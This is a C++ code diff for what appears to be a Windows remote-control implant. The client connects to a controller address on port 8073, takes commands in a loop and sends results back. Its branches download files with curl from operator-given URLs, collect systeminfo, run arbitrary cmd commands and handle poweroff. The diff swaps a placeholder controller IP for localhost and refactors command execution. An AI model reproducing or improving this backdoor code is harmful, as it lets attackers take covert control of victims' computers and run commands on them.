@@ -26,7 +26,7 @@ void start_connect() {
 	sockaddr_in addr = {};
 	addr.sin_family = AF_INET;
 	addr.sin_port = htons(8073);
-	inet_pton(AF_INET, "控制IP", &addr.sin_addr);
+	inet_pton(AF_INET, "127.0.0.1", &addr.sin_addr);
 	int c = connect(sock, (sockaddr*)&addr, sizeof(addr));
 	if (c == SOCKET_ERROR) {
 		cout << WSAGetLastError();
@@ -40,7 +40,7 @@ void start_connect() {
 		string command;
 		int i = RecvFrame(sock, command);
 		if (i < 0) {
-			cout << WSAGetLastError << endl;
+			cout << WSAGetLastError() << endl;
 			return;
 		}
 		else if (i > 0) {
@@ -49,23 +49,21 @@ void start_connect() {
 				SendFrame(sock, "curl command");
 				RecvFrame(sock, recv);
 				recv = "curl -O " + recv;
-				system(recv.c_str());
-				std::string output = GetConsoleContent();
+				std::string output = CommandRun(recv);
 				SendFrame(sock, output);
 			}
 			else if (command == "systeminfo") {
-				system("cls");
-				system("systeminfo");
-				string info = GetConsoleContent();
+				string info = CommandRun("systeminfo");
 				SendFrame(sock, info);
 			}
 			else if (command == "cmd") {
 				string recv;
 				SendFrame(sock, "cmd command");
 				RecvFrame(sock, recv);
-				system("cls");
-				system(recv.c_str());
-				std::string output = GetConsoleContent();
+				std::string output = CommandRun(recv);
+					if (output.empty()) {
+						output = "No result";
+					}
 				SendFrame(sock, output);
 			}
 			else if (command == "poweroff") {
